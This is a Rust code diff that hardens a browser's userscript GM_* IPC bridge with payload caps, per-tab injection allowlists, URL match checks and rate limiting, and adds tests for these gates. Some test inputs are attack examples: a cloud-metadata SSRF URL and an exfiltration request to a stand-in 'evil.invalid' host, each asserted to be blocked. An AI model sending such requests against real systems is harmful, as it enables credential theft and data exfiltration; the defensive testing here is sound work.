@@ -6,19 +6,35 @@
 
 use crate::theme::ChromePalette;
 use anyhow::{Result, bail};
+use browser_core::TabId;
 use browser_ipc::UserscriptPayload;
 use gpui::{AnyElement, App, MouseButton, MouseDownEvent, Window, deferred, div, prelude::*, px};
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, HashMap, HashSet};
 use std::path::PathBuf;
 use std::sync::{Arc, Mutex};
+use std::time::Instant;
 use userscript_engine::{
     CompiledScriptMatcher, GmBridge, GmBridgePolicy, GmBridgeRequest, RegisteredMenuCommand,
     UserscriptInstallDiff, UserscriptMetadata, UserscriptRegistry, UserscriptStorage,
     build_isolated_world_bundle,
 };
 
+/// Hard cap for a single `GM_*` IPC `payload_json` (ADR-0008 Gate-0; declared max is 256 KiB).
+pub const GM_MAX_PAYLOAD_BYTES: usize = 64 * 1024;
+/// Sustained per-`(tab, script)` `GM_*` request rate (requests per second).
+pub const GM_RATE_PER_SEC: f64 = 20.0;
+/// Burst capacity of the per-`(tab, script)` `GM_*` token bucket.
+pub const GM_RATE_BURST: f64 = 40.0;
+
+#[derive(Debug, Clone, Copy)]
+struct GmRateBucket {
+    tokens: f64,
+    last: Instant,
+}
+
 struct CachedCompiledUserscript {
     matcher: CompiledScriptMatcher,
+    metadata: UserscriptMetadata,
     payload: UserscriptPayload,
 }
 
@@ -43,6 +59,10 @@ pub struct UserscriptPanelState {
     gm_bridge: Option<Arc<GmBridge>>,
     compiled_cache: Vec<CachedCompiledUserscript>,
     cache_dirty: bool,
+    /// Per-tab set of `script_id`s the shell has pushed to that tab's engine (`SetUserscripts`).
+    /// A `GM_*` request is honoured only for ids the shell itself injected into that tab.
+    injected: HashMap<TabId, HashSet<String>>,
+    rate_limits: HashMap<(TabId, String), GmRateBucket>,
     pub pending_diff: Option<UserscriptInstallDiff>,
     pub pending_source: Option<String>,
     pub installed_summaries: Vec<(String, String, String, bool)>,
@@ -69,6 +89,8 @@ impl UserscriptPanelState {
             gm_bridge: None,
             compiled_cache: Vec::new(),
             cache_dirty: true,
+            injected: HashMap::new(),
+            rate_limits: HashMap::new(),
             pending_diff: None,
             pending_source: None,
             installed_summaries: Vec::new(),
@@ -126,12 +148,24 @@ impl UserscriptPanelState {
     }
 
     /// Parses an incoming engine `UserscriptGmRequest` (`op`, `payload_json`) into a typed
-    /// [`GmBridgeRequest`], enforcing the trusted `page_origin` on `xml_http_request`.
+    /// [`GmBridgeRequest`]. The IPC `op` is authoritative: a payload-supplied `"op"` that
+    /// disagrees is rejected (fail closed), and `page_origin` is always bound from the trusted
+    /// tab URL on `xml_http_request`.
     pub fn parse_gm_request(
         op: &str,
         payload_json: &str,
         page_origin: &str,
     ) -> std::result::Result<GmBridgeRequest, String> {
+        let op = op.trim();
+        if op.is_empty() {
+            return Err("GM_* request is missing its IPC op".to_owned());
+        }
+        if payload_json.len() > GM_MAX_PAYLOAD_BYTES {
+            return Err(format!(
+                "GM_* payload of {} bytes exceeds the {GM_MAX_PAYLOAD_BYTES}-byte cap",
+                payload_json.len()
+            ));
+        }
         let mut val: serde_json::Value = if payload_json.trim().is_empty() {
             serde_json::json!({})
         } else {
@@ -141,10 +175,15 @@ impl UserscriptPanelState {
         let obj = val
             .as_object_mut()
             .ok_or_else(|| "GM_* payload must be a JSON object".to_owned())?;
-        if !obj.contains_key("op") && !op.trim().is_empty() {
-            obj.insert("op".to_owned(), serde_json::Value::String(op.to_owned()));
+        if let Some(payload_op) = obj.get("op")
+            && payload_op.as_str() != Some(op)
+        {
+            return Err(format!(
+                "GM_* payload op {payload_op} does not match IPC op '{op}'"
+            ));
         }
-        if obj.get("op").and_then(serde_json::Value::as_str) == Some("xml_http_request") {
+        obj.insert("op".to_owned(), serde_json::Value::String(op.to_owned()));
+        if op == "xml_http_request" {
             // Always bind `page_origin` from the trusted browser tab URL (never script-spoofable).
             obj.insert(
                 "page_origin".to_owned(),
@@ -155,34 +194,130 @@ impl UserscriptPanelState {
             .map_err(|e| format!("unsupported or malformed GM_* request '{op}': {e}"))
     }
 
-    /// Validates a live `GM_*` IPC request against `--safe-mode`, installed/enabled script state,
-    /// and payload schema, returning the [`GmBridge`], verified [`UserscriptMetadata`], and typed
-    /// [`GmBridgeRequest`] ready for async off-UI-thread execution on Tokio.
+    /// Token-bucket limiter (`GM_RATE_PER_SEC`, burst `GM_RATE_BURST`) per `(tab, script)`.
+    fn rate_limit_allows(&mut self, tab_id: TabId, script_id: &str, now: Instant) -> bool {
+        let bucket = self
+            .rate_limits
+            .entry((tab_id, script_id.to_owned()))
+            .or_insert(GmRateBucket {
+                tokens: GM_RATE_BURST,
+                last: now,
+            });
+        let elapsed = now.saturating_duration_since(bucket.last).as_secs_f64();
+        bucket.tokens = (bucket.tokens + elapsed * GM_RATE_PER_SEC).min(GM_RATE_BURST);
+        bucket.last = now;
+        if bucket.tokens >= 1.0 {
+            bucket.tokens -= 1.0;
+            true
+        } else {
+            false
+        }
+    }
+
+    /// Forgets all injection + rate-limit state for a closed tab.
+    pub fn forget_tab(&mut self, tab_id: TabId) {
+        self.injected.remove(&tab_id);
+        self.rate_limits.retain(|(t, _), _| *t != tab_id);
+    }
+
+    /// Matches userscripts for `tab_id`'s URL and records exactly which `script_id`s the shell
+    /// injects into that tab (the allowlist consulted by [`Self::prepare_gm_dispatch`]).
+    pub fn matched_payloads_for_tab(&mut self, tab_id: TabId, url: &str) -> Vec<UserscriptPayload> {
+        let payloads = self.matched_payloads_for_url(url);
+        if payloads.is_empty() {
+            self.injected.remove(&tab_id);
+        } else {
+            self.injected.insert(
+                tab_id,
+                payloads.iter().map(|p| p.script_id.clone()).collect(),
+            );
+        }
+        payloads
+    }
+
+    /// Validates a live `GM_*` IPC request and returns the [`GmBridge`], verified
+    /// [`UserscriptMetadata`], and typed [`GmBridgeRequest`] for async off-UI-thread execution.
+    ///
+    /// Fails closed unless ALL hold: not `--safe-mode`; payload `<= 64 KiB`; `script_id` was
+    /// injected by the shell into THIS tab; the tab's committed URL still matches the script's
+    /// `@match`; the per-`(tab, script)` rate limit has capacity; the IPC `op` is authoritative.
+    /// Uses only the in-memory compiled cache (zero SQLite on the hot path).
     pub fn prepare_gm_dispatch(
         &mut self,
+        tab_id: TabId,
+        committed_url: &str,
         script_id: &str,
         op: &str,
         payload_json: &str,
-        page_origin: &str,
+    ) -> std::result::Result<(Arc<GmBridge>, UserscriptMetadata, GmBridgeRequest), String> {
+        self.prepare_gm_dispatch_at(
+            tab_id,
+            committed_url,
+            script_id,
+            op,
+            payload_json,
+            Instant::now(),
+        )
+    }
+
+    fn prepare_gm_dispatch_at(
+        &mut self,
+        tab_id: TabId,
+        committed_url: &str,
+        script_id: &str,
+        op: &str,
+        payload_json: &str,
+        now: Instant,
     ) -> std::result::Result<(Arc<GmBridge>, UserscriptMetadata, GmBridgeRequest), String> {
         if self.safe_mode {
             return Err("Safe Mode is active: all userscript GM_* APIs are disabled".to_owned());
         }
-        let req = Self::parse_gm_request(op, payload_json, page_origin)?;
-        let reg = self
-            .ensure_registry()
-            .map_err(|e| format!("userscript registry unavailable: {e}"))?;
-        let installed = reg
-            .list_installed()
-            .map_err(|e| format!("failed to list installed userscripts: {e}"))?;
-        let entry = installed
-            .into_iter()
-            .find(|s| s.script_id == script_id && s.enabled)
+        if payload_json.len() > GM_MAX_PAYLOAD_BYTES {
+            return Err(format!(
+                "GM_* payload of {} bytes exceeds the {GM_MAX_PAYLOAD_BYTES}-byte cap",
+                payload_json.len()
+            ));
+        }
+        if !self
+            .injected
+            .get(&tab_id)
+            .is_some_and(|ids| ids.contains(script_id))
+        {
+            return Err(format!(
+                "userscript '{script_id}' was not injected into this tab"
+            ));
+        }
+        let entry = self
+            .compiled_cache
+            .iter()
+            .find(|e| e.payload.script_id == script_id)
             .ok_or_else(|| format!("userscript '{script_id}' is not installed or is disabled"))?;
+        if !entry.matcher.matches_url(committed_url, false) {
+            return Err(format!(
+                "userscript '{script_id}' does not match the tab's committed URL"
+            ));
+        }
+        let metadata = entry.metadata.clone();
+        let page_origin = url::Url::parse(committed_url)
+            .map(|u| u.origin().ascii_serialization())
+            .unwrap_or_default();
+        if !self.rate_limit_allows(tab_id, script_id, now) {
+            return Err(format!(
+                "userscript '{script_id}' exceeded the GM_* rate limit ({GM_RATE_PER_SEC}/s, burst {GM_RATE_BURST})"
+            ));
+        }
+        let req = Self::parse_gm_request(op, payload_json, &page_origin)?;
         let bridge = self
             .ensure_gm_bridge()
             .map_err(|e| format!("userscript GM bridge unavailable: {e}"))?;
-        Ok((bridge, entry.parsed.metadata, req))
+        Ok((bridge, metadata, req))
+    }
+
+    /// Synchronously persists any debounced `GM_setValue` / `GM_deleteValue` writes (shutdown).
+    pub fn flush_gm_kv(&self) {
+        if let Some(ref bridge) = self.gm_bridge {
+            bridge.flush_kv_blocking();
+        }
     }
 
     /// Opens or closes the Userscripts overlay from trusted chrome (`Cmd+Shift+P -> Userscripts`).
@@ -311,16 +446,21 @@ impl UserscriptPanelState {
             return;
         }
         let storage_arc = self.ensure_storage().ok();
+        // Memory-first KV (includes debounced, not-yet-flushed `GM_setValue` writes).
+        let gm_bridge_for_kv = self.ensure_gm_bridge().ok();
         for entry in installed.into_iter().filter(|e| e.enabled) {
             let Ok(matcher) = CompiledScriptMatcher::compile(&entry.parsed.metadata) else {
                 continue;
             };
-            let kv_snapshot = storage_arc
+            let kv_snapshot = gm_bridge_for_kv
                 .as_ref()
-                .and_then(|st| {
-                    st.lock()
-                        .ok()
-                        .and_then(|g| g.export_sync_snapshot(&entry.script_id).ok())
+                .and_then(|b| b.kv_snapshot(&entry.script_id).ok())
+                .or_else(|| {
+                    storage_arc.as_ref().and_then(|st| {
+                        st.lock()
+                            .ok()
+                            .and_then(|g| g.export_sync_snapshot(&entry.script_id).ok())
+                    })
                 })
                 .unwrap_or_default();
             let mut required_sources = Vec::with_capacity(entry.parsed.metadata.requires.len());
@@ -372,6 +512,7 @@ impl UserscriptPanelState {
                 let meta = &entry.parsed.metadata;
                 self.compiled_cache.push(CachedCompiledUserscript {
                     matcher,
+                    metadata: meta.clone(),
                     payload: UserscriptPayload {
                         script_id: entry.script_id,
                         name: meta.name.clone(),
@@ -748,11 +889,7 @@ mod tests {
         assert!(safe_ui.approve_pending_install().is_err());
     }
 
-    #[test]
-    fn gm_ipc_dispatch_enforces_grants_ssrf_kv_menu_and_safe_mode() {
-        let dir = tempdir().expect("tempdir");
-        let mut ui = UserscriptPanelState::new(dir.path().to_path_buf(), false);
-        let script = "// ==UserScript==\n\
+    const GM_TEST_SCRIPT: &str = "// ==UserScript==\n\
                       // @name         Pass6 GM IPC Test\n\
                       // @namespace    https://rust-browser.local/test\n\
                       // @version      1.0.0\n\
@@ -766,22 +903,43 @@ mod tests {
                       // @connect      api.example.org\n\
                       // ==/UserScript==\n\
                       GM_addStyle('body { opacity: 1; }');\n";
-        let diff = ui.preview_userscript_source(script).expect("preview");
+    const GM_TEST_URL: &str = "https://example.org/page";
+
+    /// Installs [`GM_TEST_SCRIPT`] and injects it into a fresh tab the way navigation does.
+    fn install_and_inject(ui: &mut UserscriptPanelState) -> (String, TabId) {
+        let diff = ui.preview_userscript_source(GM_TEST_SCRIPT).expect("preview");
+        assert!(
+            diff.summary_lines
+                .iter()
+                .any(|l| l == userscript_engine::GM_STORAGE_VISIBILITY_WARNING),
+            "install diff must carry the GM storage visibility warning"
+        );
         let script_id = diff.script_id.clone();
         ui.approve_pending_install().expect("install");
+        let tab = TabId::new();
+        assert_eq!(ui.matched_payloads_for_tab(tab, GM_TEST_URL).len(), 1);
+        (script_id, tab)
+    }
+
+    #[test]
+    fn gm_ipc_dispatch_enforces_grants_ssrf_kv_menu_and_safe_mode() {
+        let dir = tempdir().expect("tempdir");
+        let mut ui = UserscriptPanelState::new(dir.path().to_path_buf(), false);
+        let (script_id, tab) = install_and_inject(&mut ui);
 
         let rt = tokio::runtime::Builder::new_current_thread()
             .enable_all()
             .build()
             .expect("tokio rt");
 
-        // 1. Persistent SQLite KV set/get/list roundtrip
+        // 1. In-memory KV set/get roundtrip (write-behind persisted to SQLite on flush)
         let (bridge, meta, req) = ui
             .prepare_gm_dispatch(
+                tab,
+                GM_TEST_URL,
                 &script_id,
                 "set_value",
                 r#"{"key":"theme","value":"solarized"}"#,
-                "https://example.org",
             )
             .expect("prepare set_value");
         let resp = rt.block_on(bridge.handle(&meta, req)).expect("set_value ok");
@@ -789,10 +947,11 @@ mod tests {
 
         let (bridge, meta, req) = ui
             .prepare_gm_dispatch(
+                tab,
+                GM_TEST_URL,
                 &script_id,
                 "get_value",
                 r#"{"key":"theme","default_value":null}"#,
-                "https://example.org",
             )
             .expect("prepare get_value");
         let resp = rt.block_on(bridge.handle(&meta, req)).expect("get_value ok");
@@ -800,14 +959,22 @@ mod tests {
             resp,
             userscript_engine::GmBridgeResponse::Value { value } if value == "solarized"
         ));
+        assert_eq!(bridge.flush_kv_blocking(), 0);
+        assert_eq!(bridge.kv_pending_len(), 0);
+        let persisted = UserscriptStorage::open(&dir.path().join("userscripts_kv.sqlite"))
+            .expect("reopen kv db")
+            .gm_get_value(&script_id, "theme")
+            .expect("read kv");
+        assert_eq!(persisted, Some(serde_json::json!("solarized")));
 
         // 2. GM_registerMenuCommand surfaces into registered_menu_commands
         let (bridge, meta, req) = ui
             .prepare_gm_dispatch(
+                tab,
+                GM_TEST_URL,
                 &script_id,
                 "register_menu_command",
                 r#"{"caption":"Toggle Zen Reader","access_key":"z"}"#,
-                "https://example.org",
             )
             .expect("prepare register_menu_command");
         let resp = rt.block_on(bridge.handle(&meta, req)).expect("register ok");
@@ -822,45 +989,129 @@ mod tests {
         // 3. Un-granted GM_setClipboard is denied by GmBridge
         let (bridge, meta, req) = ui
             .prepare_gm_dispatch(
+                tab,
+                GM_TEST_URL,
                 &script_id,
                 "set_clipboard",
                 r#"{"data":"secret","mime_type":"text/plain"}"#,
-                "https://example.org",
             )
             .expect("prepare set_clipboard");
         assert!(rt.block_on(bridge.handle(&meta, req)).is_err());
 
         // 4. SSRF cloud metadata + undeclared @connect host are blocked fail-closed
-        let (bridge, meta, req) = ui
-            .prepare_gm_dispatch(
-                &script_id,
-                "xml_http_request",
-                r#"{"request":{"method":"GET","url":"http://169.254.169.254/latest/meta-data/"}}"#,
-                "https://example.org",
-            )
-            .expect("prepare ssrf xhr");
-        assert!(rt.block_on(bridge.handle(&meta, req)).is_err());
-
-        let (bridge, meta, req) = ui
-            .prepare_gm_dispatch(
-                &script_id,
-                "xml_http_request",
-                r#"{"request":{"method":"GET","url":"https://evil.invalid/exfil"}}"#,
-                "https://example.org",
-            )
-            .expect("prepare undeclared connect xhr");
-        assert!(rt.block_on(bridge.handle(&meta, req)).is_err());
+        for url in ["http://169.254.169.254/latest/meta-data/", "https://evil.invalid/exfil"] {
+            let payload = format!(r#"{{"request":{{"method":"GET","url":"{url}"}}}}"#);
+            let (bridge, meta, req) = ui
+                .prepare_gm_dispatch(tab, GM_TEST_URL, &script_id, "xml_http_request", &payload)
+                .expect("prepare xhr");
+            assert!(rt.block_on(bridge.handle(&meta, req)).is_err(), "{url}");
+        }
 
         // 5. Safe Mode rejects ALL GM_* dispatches fail-closed
         ui.set_safe_mode(true);
         let safe_err = ui
             .prepare_gm_dispatch(
+                tab,
+                GM_TEST_URL,
                 &script_id,
                 "get_value",
                 r#"{"key":"theme"}"#,
-                "https://example.org",
             )
             .expect_err("safe mode must block GM_*");
         assert!(safe_err.contains("Safe Mode"));
+    }
+
+    #[test]
+    fn gm_ipc_gate0_hardening_fails_closed() {
+        let dir = tempdir().expect("tempdir");
+        let mut ui = UserscriptPanelState::new(dir.path().to_path_buf(), false);
+        let (script_id, tab) = install_and_inject(&mut ui);
+        let get = r#"{"key":"k","default_value":null}"#;
+
+        // Baseline: the legitimate request passes (payload op equal to IPC op is accepted).
+        ui.prepare_gm_dispatch(tab, GM_TEST_URL, &script_id, "get_value", get)
+            .expect("baseline get_value");
+        ui.prepare_gm_dispatch(
+            tab,
+            GM_TEST_URL,
+            &script_id,
+            "get_value",
+            r#"{"op":"get_value","key":"k"}"#,
+        )
+        .expect("matching payload op is accepted");
+
+        // 1. Payload `op` that disagrees with the IPC `op` is rejected (never preferred).
+        let err = ui
+            .prepare_gm_dispatch(
+                tab,
+                GM_TEST_URL,
+                &script_id,
+                "get_value",
+                r#"{"op":"xml_http_request","key":"k","request":{"method":"GET","url":"https://api.example.org/"}}"#,
+            )
+            .expect_err("mismatched payload op must fail");
+        assert!(err.contains("does not match IPC op"), "{err}");
+        assert!(
+            UserscriptPanelState::parse_gm_request("", "{}", "https://example.org").is_err(),
+            "empty IPC op must fail"
+        );
+
+        // 2. A `script_id` the shell never injected into this tab (or any tab) fails closed.
+        let err = ui
+            .prepare_gm_dispatch(tab, GM_TEST_URL, "forged-script-id", "get_value", get)
+            .expect_err("uninjected script_id");
+        assert!(err.contains("not injected"), "{err}");
+        let other_tab = TabId::new();
+        let err = ui
+            .prepare_gm_dispatch(other_tab, GM_TEST_URL, &script_id, "get_value", get)
+            .expect_err("script injected into a different tab must not be honoured here");
+        assert!(err.contains("not injected"), "{err}");
+
+        // 3. Committed URL no longer matches the script's @match.
+        let err = ui
+            .prepare_gm_dispatch(tab, "https://evil.example/", &script_id, "get_value", get)
+            .expect_err("URL-mismatched @match");
+        assert!(err.contains("does not match"), "{err}");
+
+        // 4. Oversized payload (> 64 KiB).
+        let big = format!(
+            r#"{{"key":"k","value":"{}"}}"#,
+            "A".repeat(GM_MAX_PAYLOAD_BYTES + 1)
+        );
+        let err = ui
+            .prepare_gm_dispatch(tab, GM_TEST_URL, &script_id, "set_value", &big)
+            .expect_err("oversized payload");
+        assert!(err.contains("exceeds"), "{err}");
+
+        // 5. Per-(tab, script) token bucket: burst 40, then 20/s refill.
+        let mut limited = UserscriptPanelState::new(dir.path().to_path_buf(), false);
+        let (sid, tab2) = install_and_inject(&mut limited);
+        let t0 = Instant::now();
+        for i in 0..40 {
+            assert!(
+                limited.rate_limit_allows(tab2, &sid, t0),
+                "burst request {i} must pass"
+            );
+        }
+        assert!(!limited.rate_limit_allows(tab2, &sid, t0), "41st burst request must fail");
+        let err = limited
+            .prepare_gm_dispatch_at(tab2, GM_TEST_URL, &sid, "get_value", get, t0)
+            .expect_err("rate-limited dispatch");
+        assert!(err.contains("rate limit"), "{err}");
+        let later = t0 + std::time::Duration::from_secs(1);
+        for i in 0..20 {
+            assert!(limited.rate_limit_allows(tab2, &sid, later), "refill {i}");
+        }
+        assert!(!limited.rate_limit_allows(tab2, &sid, later));
+        // A different tab keeps its own independent bucket.
+        let tab3 = TabId::new();
+        assert!(limited.rate_limit_allows(tab3, &sid, t0));
+
+        // 6. Closing a tab revokes its injection allowlist.
+        ui.forget_tab(tab);
+        let err = ui
+            .prepare_gm_dispatch(tab, GM_TEST_URL, &script_id, "get_value", get)
+            .expect_err("closed tab");
+        assert!(err.contains("not injected"), "{err}");
     }
 }
